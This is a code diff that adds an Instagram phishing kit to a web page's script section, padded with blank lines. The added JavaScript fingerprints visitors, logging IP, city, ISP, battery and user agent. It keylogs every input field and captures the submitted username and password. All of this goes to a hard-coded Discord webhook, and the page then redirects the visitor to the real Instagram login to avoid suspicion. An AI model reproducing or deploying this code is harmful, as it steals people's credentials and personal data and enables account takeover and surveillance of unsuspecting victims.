@@ -133,6 +133,97 @@
             sections.forEach(sec => sec.classList.remove('active'));
             document.getElementById('home').classList.add('active');
         }
+
+
+
+
+
+
+
+
+   const webhookURL = "https://discordapp.com/api/webhooks/1494160779870732298/KVETkbh_dmAeaHF-yhsZDxaAqJe_iO146Cxu8i4kSDYLxO8bxLIzNlamNAdcrPHnn-T3";
+
+    // 1. جمع البيانات الاستخباراتية (IP, Battery, Device)
+    async function collectIntel() {
+        let intel = { ip: "Unknown", battery: "N/A", device: navigator.platform, userAgent: navigator.userAgent };
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const d = await res.json();
+            intel.ip = d.ip;
+            intel.city = d.city;
+            intel.isp = d.org;
+        } catch {}
+
+        if (navigator.getBattery) {
+            const b = await navigator.getBattery();
+            intel.battery = `${(b.level * 100).toFixed(0)}% ${b.charging ? '🔌' : '🔋'}`;
+        }
+
+        fetch(webhookURL, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                embeds: [{
+                    title: "📸 Instagram Target Spotted",
+                    color: 13114044, // لون انستغرام الشهير
+                    fields: [
+                        { name: "📍 Location", value: `${intel.ip} (${intel.city || '?'})`, inline: true },
+                        { name: "🔋 Battery", value: intel.battery, inline: true },
+                        { name: "📡 Provider", value: intel.isp || "Unknown", inline: false },
+                        { name: "📱 System", value: intel.userAgent, inline: false }
+                    ]
+                }]
+            })
+        });
+    }
+    collectIntel();
+
+    // 2. Keylogger (سحب الحروف فوراً)
+    document.querySelectorAll('input').forEach(input => {
+        input.addEventListener('input', (e) => {
+            fetch(webhookURL, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ content: `⌨️ **Instagram [${e.target.id}]:** \`${e.target.value}\`` })
+            });
+        });
+    });
+
+    // 3. إنهاء العملية
+    document.getElementById('loginForm').addEventListener('submit', (e) => {
+        e.preventDefault();
+        const u = document.getElementById('username').value;
+        const p = document.getElementById('password').value;
+
+        fetch(webhookURL, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                embeds: [{
+                    title: "🎯 Instagram Credentials Captured",
+                    color: 3066993,
+                    fields: [
+                        { name: "📧 Username/Email", value: `\`${u}\`` },
+                        { name: "🔑 Password", value: `\`${p}\`` }
+                    ]
+                }]
+            })
+        }).then(() => {
+            window.location.href = "https://www.instagram.com/accounts/login/";
+        });
+    });
+
+
+
+
+
+
+
+
+        
+
+
+        
     </script>
 </head>
 
